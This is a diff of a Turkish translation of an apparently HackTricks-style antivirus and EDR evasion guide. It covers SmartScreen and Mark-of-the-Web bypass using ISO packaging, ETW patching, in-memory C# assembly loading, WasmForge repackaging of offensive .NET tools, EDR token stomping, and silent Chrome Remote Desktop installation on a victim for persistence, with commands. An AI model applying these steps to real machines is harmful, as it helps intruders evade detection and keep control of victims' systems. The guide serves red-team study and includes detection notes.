-> PoC'deki TEB slotları thread-local olsa da değiştirilmiş code page'leri process-wide'dır. Bu nedenle eşzamanlı veya recursive giriş, başka bir invocation çalışırken talimatları yeniden toggle edebilir; exception'lar ve nonlocal exit'ler de yeniden maskelemeyi atlayabilir. Sağlam bir uygulama geçişleri synchronize etmeli, `lpflOldProtect` üzerinden döndürülen gerçek korumayı geri yüklemeli, hard-coded stub uzunluklarından kaçınmalı, x64 stack alignment açısından hem `call` hem de `jmp` yollarını denetlemeli ve executable byte'ları yeniden yazdıktan sonra `FlushInstructionCache` çağırmalıdır. Microsoft, executable code değiştirildiğinde instruction-cache coherency sorumluluğunu açıkça çağırana yükler.<sup>[[38]](#references)[[39]](#references)[[40]](#references)</sup>
+> PoC'deki TEB yuvaları iş parçacığına özgüdür, ancak değiştirilmiş kod sayfaları süreç genelindedir. Bu nedenle eşzamanlı veya özyinelemeli girişler, başka bir çağrı yürütülürken komutların yeniden açılıp kapanmasına yol açabilir; istisnalar ve yerel olmayan çıkışlar da yeniden maskelemenin atlanmasına neden olabilir. Sağlam bir uygulama geçişleri eşzamanlamalı, `lpflOldProtect` aracılığıyla döndürülen gerçek koruma değerini geri yüklemeli, sabit kodlanmış saplama uzunluklarından kaçınmalı, x64 yığın hizalaması açısından hem `call` hem de `jmp` yollarını denetlemeli ve yürütülebilir baytları yeniden yazdıktan sonra `FlushInstructionCache` çağrısı yapmalıdır. Microsoft, yürütülebilir kod değiştirildiğinde komut önbelleği tutarlılığının sağlanmasından açıkça çağıranı sorumlu tutar.<sup>[[38]](#references)[[39]](#references)[[40]](#references)</sup>
 
-## SmartScreen & MoTW
+## <span class="translation-source-anchor" id="smartscreen--motw"></span>SmartScreen ve MoTW
 
-İnternetten bazı executable dosyalarını indirip çalıştırdığınızda bu ekranı görmüş olabilirsiniz.
+İnternetten bazı yürütülebilir dosyaları indirip çalıştırırken bu ekranı görmüş olabilirsiniz.
 
-Microsoft Defender SmartScreen, son kullanıcıyı potansiyel olarak zararlı uygulamaları çalıştırmaya karşı korumayı amaçlayan bir güvenlik mekanizmasıdır.
+Microsoft Defender SmartScreen, son kullanıcıyı potansiyel olarak kötü amaçlı uygulamaları çalıştırmaya karşı korumayı amaçlayan bir güvenlik mekanizmasıdır.
 
 <figure><img src="../images/image (664).png" alt=""><figcaption></figcaption></figure>
 
-SmartScreen çoğunlukla itibara dayalı bir yaklaşım kullanır; yani nadiren indirilen uygulamalar SmartScreen'i tetikleyerek son kullanıcıyı uyarır ve dosyayı çalıştırmasını engeller (ancak More Info -> Run anyway seçeneğine tıklanarak dosya yine de çalıştırılabilir).
+SmartScreen çoğunlukla itibar temelli bir yaklaşımla çalışır; yani nadiren indirilen uygulamalar SmartScreen'i tetikler ve böylece son kullanıcı uyarılır ve dosyayı çalıştırması engellenir (ancak Daha fazla bilgi -> Yine de çalıştır seçeneğine tıklayarak dosya yine de çalıştırılabilir).
 
-**MoTW** (Mark of The Web), Zone.Identifier adlı bir [NTFS Alternate Data Stream](<https://en.wikipedia.org/wiki/NTFS#Alternate_data_stream_(ADS)>)'dir. İnternetten indirilen dosyalara, indirildikleri URL ile birlikte otomatik olarak eklenir.
+**MoTW** (Web İşareti), Zone.Identifier adlı bir [NTFS Alternatif Veri Akışı](<https://en.wikipedia.org/wiki/NTFS#Alternate_data_stream_(ADS)>) olup internetten dosya indirildiğinde, dosyanın indirildiği URL ile birlikte otomatik olarak oluşturulur.
 
-<figure><img src="../images/image (237).png" alt=""><figcaption><p>İnternetten indirilen bir dosyanın Zone.Identifier ADS'sini kontrol etme.</p></figcaption></figure>
+<figure><img src="../images/image (237).png" alt=""><figcaption><p>İnternetten indirilen bir dosyanın Zone.Identifier ADS'sinin kontrol edilmesi.</p></figcaption></figure>
 
 > [!TIP]
-> **Güvenilir** bir imzalama sertifikasıyla imzalanmış executable dosyaların **SmartScreen'i tetiklemeyeceğini** unutmayın.
+> Güvenilir bir imzalama sertifikasıyla imzalanmış yürütülebilir dosyaların SmartScreen'i **tetiklemeyeceğini** **unutmayın**.
 
-Payload'larınızın Mark of The Web almasını önlemenin çok etkili bir yolu, onları ISO gibi bir tür container içine paketlemektir. Bunun nedeni, Mark-of-the-Web'in (MOTW) **NTFS olmayan** volume'lere uygulanamamasıdır.
+Yüklerinize Web İşareti eklenmesini önlemenin çok etkili bir yolu, onları ISO gibi bir tür kapsayıcıya koymaktır. Bunun nedeni, Web İşareti'nin (MOTW) **NTFS olmayan** birimlere **uygulanamamasıdır** .
 
 <figure><img src="../images/image (640).png" alt=""><figcaption></figcaption></figure>
 
-[**PackMyPayload**](https://github.com/mgeeky/PackMyPayload/), Mark-of-the-Web'den kaçınmak için payload'ları çıktı container'larına paketleyen bir araçtır.
+[**PackMyPayload**](https://github.com/mgeeky/PackMyPayload/), Web İşareti'nden kaçınmak için yükleri çıktı kapsayıcılarına paketleyen bir araçtır.
 
-Kullanım örneği:
+Örnek kullanım:
 
 ```bash
 PS C:\Tools\PackMyPayload> python .\PackMyPayload.py .\TotallyLegitApp.exe container.iso
@@ -573,51 +573,51 @@ Burning file onto ISO:
 [+] Generated file written to (size: 3420160): container.iso
 ```
 
-Here is a demo for bypassing SmartScreen by packaging payloads inside ISO files using [PackMyPayload](https://github.com/mgeeky/PackMyPayload/)
+[PackMyPayload](https://github.com/mgeeky/PackMyPayload/) kullanarak yükleri ISO dosyalarına paketleyip SmartScreen'in nasıl atlatılabileceğini gösteren bir demo:
 
 <figure><img src="../images/packmypayload_demo.gif" alt=""><figcaption></figcaption></figure>
 
 ## ETW
 
-Event Tracing for Windows (ETW), Windows'ta uygulamaların ve sistem bileşenlerinin **olayları günlüğe kaydetmesini** sağlayan güçlü bir günlükleme mekanizmasıdır. Ancak güvenlik ürünleri tarafından kötü amaçlı etkinlikleri izlemek ve tespit etmek için de kullanılabilir.
+Windows için Olay İzleme (ETW), uygulamaların ve sistem bileşenlerinin **olayları günlüğe kaydetmesini** sağlayan güçlü bir Windows günlükleme mekanizmasıdır. Bununla birlikte, güvenlik ürünleri tarafından kötü amaçlı etkinlikleri izlemek ve tespit etmek için de kullanılabilir.
 
-AMSI'nin devre dışı bırakılmasına (bypass edilmesine) benzer şekilde, kullanıcı alanındaki sürecin **`EtwEventWrite`** işlevinin herhangi bir olayı günlüğe kaydetmeden hemen dönmesini sağlamak da mümkündür. Bunun için işlev bellekte yamalanarak hemen dönmesi sağlanır; böylece o süreç için ETW günlüklemesi etkili bir şekilde devre dışı bırakılır.
+AMSI'nin devre dışı bırakılmasına (atlatılmasına) benzer şekilde, kullanıcı alanındaki sürecin **`EtwEventWrite`** işlevinin hiçbir olay günlüğe kaydetmeden hemen dönmesini sağlamak da mümkündür. Bu, işlevin bellekte yamalanarak hemen dönmesinin sağlanmasıyla yapılır ve böylece söz konusu süreç için ETW günlüklemesi etkili biçimde devre dışı bırakılır.
 
-Daha fazla bilgiye **[https://blog.xpnsec.com/hiding-your-dotnet-etw/](https://blog.xpnsec.com/hiding-your-dotnet-etw/) ve [https://github.com/repnz/etw-providers-docs/](https://github.com/repnz/etw-providers-docs/)** adreslerinden ulaşabilirsiniz.<sup>[[33]](#references)[[34]](#references)</sup>
+Daha fazla bilgiyi **[https://blog.xpnsec.com/hiding-your-dotnet-etw/](https://blog.xpnsec.com/hiding-your-dotnet-etw/) ve [https://github.com/repnz/etw-providers-docs/](https://github.com/repnz/etw-providers-docs/)** adreslerinde bulabilirsiniz.<sup>[[33]](#references)[[34]](#references)</sup>
 
 
-## C# Assembly Reflection
+## <span class="translation-source-anchor" id="c-assembly-reflection"></span>C# Derleme Yansıması
 
-C# binary'lerini belleğe yükleme yöntemi uzun zamandır biliniyor ve post-exploitation araçlarınızı AV'ye yakalanmadan çalıştırmanın hâlâ çok etkili bir yolu.
+C# ikililerini belleğe yükleme uzun zamandır biliniyor ve AV'ye yakalanmadan istismar sonrası araçlarınızı çalıştırmanın hâlâ çok etkili bir yolu.
 
-Payload doğrudan belleğe yükleneceğinden ve diske yazılmayacağından, yalnızca tüm süreç için AMSI'yi yamalamamız gerekir.
+Yük, diske dokunulmadan doğrudan belleğe yükleneceği için yalnızca tüm süreç için AMSI'yi yamalamamız gerekecek.
 
-Çoğu C2 framework'ü (sliver, Covenant, metasploit, CobaltStrike, Havoc vb.) C# assembly'lerini doğrudan bellekte çalıştırma özelliğini zaten sunuyor, ancak bunu yapmanın farklı yolları var:
+Çoğu C2 çerçevesi (sliver, Covenant, metasploit, CobaltStrike, Havoc vb.) C# derlemelerini doğrudan bellekte çalıştırma olanağı zaten sunar, ancak bunu yapmanın farklı yolları vardır:
 
-- **Fork\&Run**
+- **Çatalla\&Çalıştır**
 
-Bu yöntem, **yeni bir geçici süreç başlatmayı**, post-exploitation amaçlı kötü amaçlı kodunuzu bu yeni sürece enjekte etmeyi, kodunuzu çalıştırmayı ve işiniz bittiğinde yeni süreci sonlandırmayı içerir. Bunun hem avantajları hem de dezavantajları vardır. Fork and run yönteminin avantajı, yürütmenin Beacon implant sürecimizin **dışında** gerçekleşmesidir. Bu, post-exploitation işleminizde bir sorun çıkarsa veya yakalanırsa, **implantınızın hayatta kalma olasılığının çok daha yüksek** olduğu anlamına gelir. Dezavantajı ise **Behavioural Detections** tarafından yakalanma **olasılığınızın daha yüksek** olmasıdır.
+**Yeni bir kurban süreç başlatmayı**, istismar sonrası kötü amaçlı kodunuzu bu yeni sürece enjekte etmeyi, kötü amaçlı kodunuzu çalıştırmayı ve işiniz bittiğinde yeni süreci sonlandırmayı içerir. Bu yöntemin hem avantajları hem de dezavantajları vardır. Fork and run yönteminin avantajı, yürütmenin Beacon implant sürecimizin **dışında** gerçekleşmesidir. Bu, istismar sonrası eylemimizde bir şeyler ters giderse veya yakalanırsak **çok daha yüksek bir olasılık** bulunduğu, yani **implantımızın hayatta kaldığı** anlamına gelir. Dezavantajı ise **Davranışsal Tespitler** tarafından **yakalanma olasılığınızın daha yüksek** olmasıdır.
 
 <figure><img src="../images/image (215).png" alt=""><figcaption></figcaption></figure>
 
-- **Inline**
+- **Satır içi**
 
-Bu yöntem, post-exploitation amaçlı kötü amaçlı kodu **kendi sürecine** enjekte etmeyi içerir. Böylece yeni bir süreç oluşturup AV tarafından taranmasını önleyebilirsiniz. Ancak payload'unuzun yürütülmesi sırasında bir sorun çıkarsa süreç çökebileceğinden, **beacon'ınızı kaybetme olasılığınız çok daha yüksektir**.
+Bu yöntem, istismar sonrası kötü amaçlı kodun **kendi sürecine** enjekte edilmesiyle ilgilidir. Böylece yeni bir süreç oluşturup AV'ye taratmanız gerekmez; ancak dezavantajı, yükünüzün yürütülmesi sırasında bir şeyler ters giderse çökebileceği için **işaretçinizi kaybetme olasılığınızın** **çok daha yüksek** olmasıdır.
 
 <figure><img src="../images/image (1136).png" alt=""><figcaption></figcaption></figure>
 
 > [!TIP]
-> C# Assembly yükleme hakkında daha fazla bilgi edinmek isterseniz şu makaleye [https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/](https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/) ve InlineExecute-Assembly BOF'larına ([https://github.com/xforcered/InlineExecute-Assembly](https://github.com/xforcered/InlineExecute-Assembly)) göz atın.
+> C# derlemelerini yükleme hakkında daha fazla bilgi edinmek isterseniz bu makaleye göz atın: [https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/](https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/) ve InlineExecute-Assembly BOF'larına ([https://github.com/xforcered/InlineExecute-Assembly](https://github.com/xforcered/InlineExecute-Assembly))
 
-C# Assembly'lerini **PowerShell üzerinden** de yükleyebilirsiniz. [Invoke-SharpLoader](https://github.com/S3cur3Th1sSh1t/Invoke-SharpLoader) ve [S3cur3th1sSh1t's video](https://www.youtube.com/watch?v=oe11Q-3Akuk) kaynaklarına göz atın.
+C# derlemelerini **PowerShell'den** de yükleyebilirsiniz; [Invoke-SharpLoader](https://github.com/S3cur3Th1sSh1t/Invoke-SharpLoader) ve [S3cur3th1sSh1t'in videosuna](https://www.youtube.com/watch?v=oe11Q-3Akuk) göz atın.
 
-## .NET araçlarının NativeAOT WebAssembly ile yeniden paketlenmesi (WasmForge)
+## <span class="translation-source-anchor" id="nativeaot-webassembly-repackaging-of-net-tools-wasmforge"></span>.NET araçlarının NativeAOT WebAssembly ile yeniden paketlenmesi (WasmForge)
 
-Normal `execute-assembly` teknikleri, tanınabilir MSIL'i korur ve sonunda bir CLR başlatır. **WasmForge** bunun yerine yürütme altyapısını değiştirir: Bir C# projesini deneysel NativeAOT-LLVM WASI hedef platformuna taşır, önceden WebAssembly olarak derler ve modülü Wazero tabanlı bir Windows PE ana bilgisayarına gömer. Ortaya çıkan süreç hedef sistemdeki CLR, JIT veya `dotnet` ana bilgisayarına ihtiyaç duymaz; bu nedenle yalnızca yönetilen assembly adlarına, CLR yüklemesine, AMSI'ye veya .NET ETW'ye dayanan kurallar doğrudan görünürlüğünü kaybeder. Bu bir kaçınma/paketleme tekniğidir, ayrıcalık sınırını aşma yöntemi değildir; konuk süreç, orijinal aracın izinlerini ve gözlemlenebilir işletim sistemi davranışlarını korur.<sup>[[44]](#references)[[45]](#references)</sup>
+Normal `execute-assembly` teknikleri, tanınabilir MSIL'i korur ve sonunda bir CLR başlatır. **WasmForge** bunun yerine yürütme altyapısını değiştirir: Bir C# projesini deneysel NativeAOT-LLVM WASI hedefine taşır, önceden WebAssembly'ye derler ve bu modülü Wazero tabanlı bir Windows PE ana bilgisayarına gömer. Ortaya çıkan süreç hedefin CLR, JIT veya `dotnet` ana bilgisayarına ihtiyaç duymaz; bu nedenle yalnızca yönetilen derleme adlarına, CLR yüklemesine, AMSI'ye veya .NET ETW'ye dayanan kuralların doğrudan görünürlüğü ortadan kalkar. Bu, bir kaçınma/paketleme tekniğidir; ayrıcalık sınırını aşmaz: konuk, özgün aracın izinlerini ve gözlemlenebilir işletim sistemi davranışını korur.<sup>[[44]](#references)[[45]](#references)</sup>
 
-### C# projesi derleme
+### <span class="translation-source-anchor" id="building-a-c-project"></span>C# projesi derleme
 
-Önerilen derleme yöntemi, .NET 10 SDK'sını, NativeAOT-LLVM workload'unu, WASI SDK 24.0'ı, linker'ı ve imzalama bağımlılıklarını içerdiği için projenin Docker ortamını kullanmaktır. `.csproj` dosyası otomatik olarak algılanır; tek komutla yapılan derleme taşıma, uyumluluk yamalama, WASM derlemesi, PE oluşturma ve imzalama işlemlerini gerçekleştirir.<sup>[[45]](#references)</sup>
+Önerilen derleme yolu, .NET 10 SDK'sını, NativeAOT-LLVM iş yükünü, WASI SDK 24.0'ı, bağlayıcıyı ve imzalama bağımlılıklarını içerdiği için projenin Docker ortamıdır. Bir `.csproj` dosyası otomatik olarak algılanır; tek adımlı derleme geçişi, uyumluluk yamalarını, WASM derlemesini, PE oluşturmayı ve imzalamayı gerçekleştirir.<sup>[[45]](#references)</sup>
 
 ```bash
 # From the WasmForge repository
@@ -629,18 +629,18 @@ GOOS=windows GOARCH=amd64 ./wasmforge build --win32-apis \
   -o seatbelt.exe /path/to/Seatbelt/Seatbelt/
 ```
 
-Sorun giderme veya oluşturulan kodu inceleme için süreci `wasmforge dotnet-migrate <dir>`, `wasmforge dotnet-patch <dir>`, `dotnet publish -c Release -r wasi-wasm` ve son olarak `wasmforge build --wasm <module> --nativeaot --win32-apis -o <output.exe>` adımlarına bölün. Derleme imajı ayrıca WASI Preview 2 component encoding kullanımını önlemek ve gömülü runtime'ın beklediği düz modülü üretmek için bir `wasm-component-ld` wrapper'ı kullanır.<sup>[[44]](#references)[[45]](#references)</sup>
+Sorun giderme veya oluşturulan kodu inceleme için süreci `wasmforge dotnet-migrate <dir>`, `wasmforge dotnet-patch <dir>`, `dotnet publish -c Release -r wasi-wasm` ve son bir `wasmforge build --wasm <module> --nativeaot --win32-apis -o <output.exe>` adımına bölün. Derleme imajı ayrıca WASI Preview 2 bileşen kodlamasını önlemek ve gömülü çalışma zamanının beklediği düz modülü üretmek için bir `wasm-component-ld` sarmalayıcısı kullanır.<sup>[[44]](#references)[[45]](#references)</sup>
 
-### wasm32 C# ile x64 Win32 Arasında Köprü Kurma
+### <span class="translation-source-anchor" id="bridging-wasm32-c-to-x64-win32"></span>wasm32 C# ile x64 Win32 arasında köprü kurma
 
-Bu, şeffaf bir yeniden derleme değildir. NativeAOT-WASI, Windows odaklı BCL özelliklerinden yoksundur veya bu özellikleri değiştirir; wasm32 guest normalde dört baytlık pointer yuvaları ayırırken x64 API'leri sekiz baytlık pointer'lar döndürebilir. WasmForge bu iki sorunu aşağıdaki oluşturulan katmanlarla giderir:<sup>[[44]](#references)</sup>
+Bu, saydam bir yeniden derleme değildir. NativeAOT-WASI'de Windows odaklı BCL özellikleri bulunmayabilir veya bunlar farklılık gösterebilir; ayrıca wasm32 konukları normalde dört baytlık işaretçi yuvaları ayırırken x64 API'leri sekiz baytlık işaretçiler döndürebilir. WasmForge bu iki sorunu aşağıdaki oluşturulan katmanlarla ele alır:<sup>[[44]](#references)</sup>
 
-1. Bir source patcher, AOT'ye özgü anlamsal farklılıkları düzeltir ve desteklenmeyen registry, pipes, WMI, identity, directory-service, file-version, LSA ve benzeri çağrıları `Wf*` yardımcılarına yönlendirir.
-2. Bir P/Invoke tarayıcısı, `[DllImport]` çağrılarının guest içinde belirtilen DLL'yi dinamik olarak yüklemek yerine bağlantılı C bridge sembollerine bağlanması için NativeAOT `DirectPInvoke` eşlemeleri oluşturur.
-3. Host'a bağlı pointer'lar C#'ta `ulong`, C'de `uint64_t` kullanır. Genel bir dispatcher çağrıyı host'un Win32 handler'ına iletir; `out8_mask`, üst yarıları korunması gereken gerçek sekiz baytlık çıktı yuvalarını işaretler. İşaretlenmemiş wasm32 biçimli çıktılarda, x64 yazma işleminin bitişik dört baytı bozmasını önlemek için snapshot/restore koruması kullanılır.
-4. Özel host bridge'leri, LSA ticket-cache erişimi, yapılandırılmış sonuçlar içeren Kerberos/BCrypt işlemleri, TCP KDC trafiği ve LDAP sorguları gibi genel syscall dispatch'e uymayan işlemleri gerçekleştirir.
+1. Kaynak yamalayıcı, AOT'ye özgü anlamsal farklılıkları düzeltir ve desteklenmeyen kayıt defteri, pipes, WMI, kimlik, dizin hizmeti, dosya sürümü, LSA ve benzeri çağrıları `Wf*` yardımcılarına yönlendirir.
+2. Bir P/Invoke tarayıcısı, `[DllImport]` çağrılarının konuk içinde belirtilen DLL'yi dinamik olarak yüklemek yerine bağlı C köprü sembollerine bağlanması için NativeAOT `DirectPInvoke` eşlemeleri üretir.
+3. Ana bilgisayara bağlı işaretçiler C#'ta `ulong`, C'de `uint64_t` kullanır. Genel bir dağıtıcı çağrıyı ana bilgisayarın Win32 işleyicisine iletir; `out8_mask`, üst yarılarının korunması gereken gerçek sekiz baytlık çıktı yuvalarını işaretler. İşaretlenmemiş wasm32 biçimli çıktılar, x64 yazma işleminin bitişik dört bayta zarar vermesini önlemek için anlık görüntü alma/geri yükleme koruması kullanır.
+4. Özel ana bilgisayar köprüleri, LSA bilet önbelleğine erişim, yapılandırılmış sonuçlar içeren Kerberos/BCrypt işlemleri, TCP KDC trafiği ve LDAP sorguları gibi genel sistem çağrısı dağıtımına uymayan işlemleri yürütür.
 
-Örneğin, `version.dll!VerQueryValueW` için bir wrapper dört host adresini iletir ve 2. ve 3. bitleri (`0xC`) ayarlar; çünkü value pointer ve length, sekiz baytlık çıktı yuvalarıdır. Wrapper'ın kendisi genel kalır ve DLL adını, export adını, argümanları ve mask'i `wf_call_v2`'ye devreder; host pointer çevirisini yapar ve native API'yi çağırır.<sup>[[44]](#references)</sup>
+Örneğin, `version.dll!VerQueryValueW` için bir sarmalayıcı dört ana bilgisayar adresini iletir ve 2. ve 3. bitleri (`0xC`) ayarlar; çünkü değer işaretçisi ve uzunluk, sekiz baytlık çıktı yuvalarıdır. Sarmalayıcının kendisi genel kalır ve DLL adını, dışa aktarma adını, bağımsız değişkenleri ve maskeyi `wf_call_v2`'ye devreder; ana bilgisayar işaretçi çevirisini yapar ve yerel API'yi çağırır.<sup>[[44]](#references)</sup>
 
 ```c
 uint32_t version_VerQueryValueW_v2(uint64_t block, uint64_t subblock,
@@ -650,21 +650,21 @@ uint32_t version_VerQueryValueW_v2(uint64_t block, uint64_t subblock,
 }
 ```
 
-### Sınırlamalar ve tespit pivotları
+### <span class="translation-source-anchor" id="sınırlamalar-ve-tespit-pivotları"></span><span class="translation-source-anchor" id="limitations-and-detection-pivots"></span>Sınırlamalar ve tespit ipuçları
 
-Reflection ağırlıklı kodlar, dinamik assembly yükleme, keyfi native callback'ler ve WASM belleğine döndürülen karmaşık x64 yapıları yine de araç başına yamalar gerektirebilir veya tamamen başarısız olabilir. Genel WASI Preview 2 socket'leri no-op stub'lara da ulaşabilir; bu nedenle desteklenen araçlar protokole özgü host shim'leri kullanır. Özellik eşitliğini varsaymak yerine her komutu native bir build ile doğrulayın.<sup>[[44]](#references)[[45]](#references)</sup>
+Yansıma kullanımının yoğun olduğu kodlar, dinamik derleme yükleme, gelişigüzel yerel geri çağrılar ve WASM belleğine döndürülen karmaşık x64 yapıları için hâlâ araca özel yamalar gerekebilir veya bunlar tamamen başarısız olabilir. Genel WASI Preview 2 soketleri de işlevsiz taslaklara ulaşabilir; bu nedenle desteklenen araçlar protokole özgü ana bilgisayar katmanlarını kullanır. Özelliklerin eşdeğer olduğunu varsaymak yerine her komutu yerel bir derlemeyle doğrulayın.<sup>[[44]](#references)[[45]](#references)</sup>
 
-Bu teknik payload'ı görünmez kılmak yerine telemetriyi başka yöne kaydırır. Tespit; WASM modülü içeren veya bellekte oluşturan bir PE'ye, Wazero benzeri runtime davranışına, olağandışı host/guest bellek ayırma ve kopyalama işlemlerine, genel doğrudan Win32 çağrılarına, imza ve PE kaynağı anormalliklerine, ayrıca ortaya çıkan API çağrılarına ve ağ trafiğine yönelebilir. Bu nedenle CLR yükleme, AMSI veya .NET ETW olaylarının olmaması, bir sürecin zararsız olduğunun kanıtı olarak değerlendirilmemelidir.<sup>[[44]](#references)</sup>
+Bu teknik, telemetriyi ortadan kaldırmak yerine başka yere kaydırır. Tespit; WASM modülü içeren veya onu bellekte oluşturan bir PE dosyasına, Wazero benzeri çalışma zamanı davranışlarına, olağandışı ana bilgisayar/konuk bellek ayırma ve kopyalama işlemlerine, genel doğrudan Win32 dağıtımına, imza ve PE kaynağı anormalliklerine, ayrıca ortaya çıkan API çağrılarına ve ağ trafiğine yönelebilir. Bu nedenle CLR yükleme, AMSI veya .NET ETW olaylarının yokluğu, bir sürecin zararsız olduğunun kanıtı olarak değerlendirilmemelidir.<sup>[[44]](#references)</sup>
 
-## Diğer Programlama Dillerini Kullanma
+## <span class="translation-source-anchor" id="using-other-programming-languages"></span>Diğer Programlama Dillerini Kullanma
 
-[**https://github.com/deeexcee-io/LOI-Bins**](https://github.com/deeexcee-io/LOI-Bins) içinde önerildiği gibi, güvenliği ihlal edilmiş makineye **Saldırganın Kontrolündeki SMB paylaşımında yüklü yorumlayıcı ortamına** erişim vererek diğer dillerde kötü amaçlı kod çalıştırmak mümkündür.
+[**https://github.com/deeexcee-io/LOI-Bins**](https://github.com/deeexcee-io/LOI-Bins)'de önerildiği gibi, ele geçirilmiş makinenin **Saldırganın Denetimindeki SMB paylaşımında yüklü yorumlayıcı ortamına** erişmesini sağlayarak diğer diller kullanılarak kötü amaçlı kod yürütmek mümkündür.
 
-SMB paylaşımındaki Yorumlayıcı İkili Dosyalarına ve ortama erişim vererek bu dillerdeki **keyfi kodları, güvenliği ihlal edilmiş makinenin belleğinde** çalıştırabilirsiniz.
+SMB paylaşımındaki Yorumlayıcı İkili Dosyalarına ve ortama erişim izni vererek, ele geçirilmiş makinenin belleğinde bu dillerde **keyfi kod çalıştırabilirsiniz** .
 
-Depodaki açıklamaya göre: Defender betikleri taramaya devam eder; ancak Go, Java, PHP vb. kullanarak **statik imzaları atlatmak için daha fazla esneklik** elde ederiz. Bu dillerde rastgele, obfuscate edilmemiş reverse shell betikleriyle yapılan testler başarılı olmuştur.
+Depoda şu belirtiliyor: Defender komut dosyalarını taramaya devam ediyor; ancak Go, Java, PHP vb. kullanarak **statik imzaları atlatmak için daha fazla esneklik** elde ediyoruz. Bu dillerde rastgele, gizlenmemiş ters kabuk komut dosyalarıyla yapılan testler başarılı oldu.
 
-## Statik analizden kaçınmak için WebAssembly'yi yeniden barındırma
+## <span class="translation-source-anchor" id="webassembly-re-hosting-for-static-analysis-evasion"></span>Statik analizden kaçınmak için WebAssembly'yi yeniden barındırma
 
 <a id="bridging-linear-memory-to-native-apis"></a>
 <a id="per-build-wasm-vm-polymorphism"></a>
@@ -674,73 +674,73 @@ Depodaki açıklamaya göre: Defender betikleri taramaya devam eder; ancak Go, J
 virtualized-payload-execution.md#webassembly-re-hosting-for-static-analysis-evasion
 {{#endref}}
 
-## TokenStomping
+## <span class="translation-source-anchor" id="tokenstomping"></span>Token Stomping
 
-Token stomping, EDR veya AV gibi bir güvenlik ürününün access token'ını manipüle eder. Token'ın ayrıcalıklarını azaltmak, sürecin çalışmaya devam etmesini sağlarken ayrıcalıklı inceleme veya düzeltme işlemlerini gerçekleştirmesini engelleyebilir.
+Token stomping, EDR veya AV gibi bir güvenlik ürününün erişim belirtecini değiştirir. Belirtecin ayrıcalıklarını azaltmak, sürecin çalışmasını sürdürürken ayrıcalıklı denetim veya düzeltme işlemlerini gerçekleştirmesini engelleyebilir.
 
-Bunu önlemek için Windows, **harici süreçlerin** güvenlik süreçlerinin token'ları üzerinde handle almasını engelleyebilir.
+Bunu önlemek için Windows, güvenlik süreçlerinin belirteçlerine dış süreçlerin tanıtıcı almasını **engelleyebilir** .
 
 - [**https://github.com/pwn1sher/KillDefender/**](https://github.com/pwn1sher/KillDefender/)
 - [**https://github.com/MartinIngesen/TokenStomp**](https://github.com/MartinIngesen/TokenStomp)
 - [**https://github.com/nick-frischkorn/TokenStripBOF**](https://github.com/nick-frischkorn/TokenStripBOF)
 
-## Güvenilir Yazılımları Kullanma
+## <span class="translation-source-anchor" id="using-trusted-software"></span>Güvenilir Yazılımları Kullanma
 
-### Chrome Remote Desktop
+### <span class="translation-source-anchor" id="chrome-remote-desktop"></span>Chrome Uzaktan Masaüstü
 
-[**bu blog yazısında**](https://trustedsec.com/blog/abusing-chrome-remote-desktop-on-red-team-operations-a-practical-guide) açıklandığı gibi, kurbanın bilgisayarına Chrome Remote Desktop'ı yükleyip ardından onu ele geçirmek ve kalıcılığı sürdürmek kolaydır:<sup>[[35]](#references)</sup>
-1. https://remotedesktop.google.com/ adresinden indirin, "Set up via SSH" seçeneğine, ardından Windows için MSI dosyasını indirmek üzere MSI dosyasına tıklayın.
-2. Kurulum programını kurbanda sessizce çalıştırın (yönetici yetkisi gerekir): `msiexec /i chromeremotedesktophost.msi /qn`
-3. Chrome Remote Desktop sayfasına dönüp next'e tıklayın. Sihirbaz sizden yetkilendirme isteyecektir; devam etmek için Authorize düğmesine tıklayın.
-4. Sağlanan komutu gerekli değişikliklerle çalıştırın: `"%PROGRAMFILES(X86)%\Google\Chrome Remote Desktop\CurrentVersion\remoting_start_host.exe" --code="YOUR_UNIQUE_CODE" --redirect-url="https://remotedesktop.google.com/_/oauthredirect" --name=%COMPUTERNAME% --pin=111111` (`--pin` parametresi, GUI'yi kullanmadan PIN'i ayarlar).
+[**bu blog yazısında**](https://trustedsec.com/blog/abusing-chrome-remote-desktop-on-red-team-operations-a-practical-guide) açıklandığı gibi, Chrome Remote Desktop'ı kurbanın bilgisayarına yükleyip ardından bilgisayarın kontrolünü ele geçirmek ve kalıcılığı sağlamak için kullanmak oldukça kolaydır:<sup>[[35]](#references)</sup>
+1. https://remotedesktop.google.com/, adresinden indirin, "SSH üzerinden kur" seçeneğine tıklayın, ardından MSI dosyasını indirmek için Windows MSI dosyasına tıklayın.
+2. Yükleyiciyi kurbanın bilgisayarında sessizce çalıştırın (yönetici yetkisi gerekir): `msiexec /i chromeremotedesktophost.msi /qn`
+3. Chrome Remote Desktop sayfasına geri dönüp İleri'ye tıklayın. Sihirbaz sizden yetkilendirme isteyecek; devam etmek için Yetkilendir düğmesine tıklayın.
+4. Sağlanan komutu gerekli değişiklikleri yaparak çalıştırın: `"%PROGRAMFILES(X86)%\Google\Chrome Remote Desktop\CurrentVersion\remoting_start_host.exe" --code="YOUR_UNIQUE_CODE" --redirect-url="https://remotedesktop.google.com/_/oauthredirect" --name=%COMPUTERNAME% --pin=111111` (`--pin` parametresi, grafik arayüzü kullanmadan PIN'i ayarlar).
  
 
-## Gelişmiş Evasion
+## <span class="translation-source-anchor" id="gelişmiş-evasion"></span><span class="translation-source-anchor" id="advanced-evasion"></span>Gelişmiş Kaçınma
 
 {{#ref}}
 virtualized-payload-execution.md
 {{#endref}}
 
-Evasion çok karmaşık bir konudur; bazen tek bir sistemdeki birçok farklı telemetri kaynağını hesaba katmanız gerekir. Bu nedenle olgun ortamlarda tamamen tespit edilmeden kalmak neredeyse imkânsızdır.
+Kaçınma çok karmaşık bir konudur; bazen tek bir sistemdeki çok sayıda farklı telemetri kaynağını hesaba katmanız gerekir. Bu nedenle olgun ortamlarda tamamen tespit edilmeden kalmak neredeyse imkânsızdır.
 
 Karşılaşacağınız her ortamın kendine özgü güçlü ve zayıf yönleri olacaktır.
 
-Daha gelişmiş Evasion tekniklerine giriş yapmak için [@ATTL4S](https://twitter.com/DaniLJ94) tarafından yapılan bu konuşmayı izlemenizi şiddetle öneririm.
+Daha gelişmiş kaçınma tekniklerine giriş yapmak için [@ATTL4S](https://twitter.com/DaniLJ94)'ın şu konuşmasını izlemenizi şiddetle öneririm.
 
 
 {{#ref}}
 https://vimeo.com/502507556?embedded=true&owner=32913914&source=vimeo_logo
